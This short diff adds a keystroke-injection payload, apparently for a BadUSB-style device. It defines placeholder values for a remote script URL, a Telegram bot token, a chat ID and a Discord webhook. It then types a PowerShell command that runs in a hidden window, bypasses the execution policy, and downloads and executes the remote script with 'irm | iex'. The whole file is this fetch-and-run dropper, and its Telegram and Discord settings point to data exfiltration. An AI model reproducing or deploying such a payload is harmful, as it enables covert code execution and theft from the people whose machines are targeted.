@@ -1,0 +1,5 @@
+DEFINE #SCRIPT_URL example.com/payload.ps1?dl=1
+DEFINE #BOT_TOKEN your-bot-token
+DEFINE #CHAT_ID your-chat-id
+DEFINE #DC_WEBHOOK your-webhook
+STRING powershell -w h -NoP -Ep Bypass -Command $botToken='#BOT_TOKEN'; $chatID='#CHAT_ID'; $webhook='#DC_WEBHOOK'; irm #SCRIPT_URL | iex
